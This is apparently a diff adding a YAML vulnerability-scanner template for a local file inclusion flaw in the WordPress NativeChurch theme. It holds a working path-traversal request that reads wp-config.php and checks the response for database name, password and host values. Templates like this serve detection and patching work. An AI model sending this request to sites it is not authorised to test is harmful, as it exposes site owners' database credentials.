@@ -1,0 +1,29 @@
+id: nativechurch-wp-theme-lfd
+info:
+  name: WordPress NativeChurch Theme - Local File Inclusion
+  severity: high
+  tags:
+  - wp-theme
+  - lfi
+  - wp
+  - packetstorm
+  - wpscan
+  - wordpress
+  - vuln
+requests:
+- method: GET
+  path:
+  - '{{BaseURL}}/wp-content/themes/NativeChurch/download/download.php?file=../../../../wp-config.php'
+  matchers-condition: and
+  matchers:
+  - type: word
+    part: body
+    condition: and
+    words:
+    - DB_NAME
+    - DB_PASSWORD
+    - DB_HOST
+    - The base configurations of the WordPress
+fingerprint:
+  technologies:
+  - wordpress
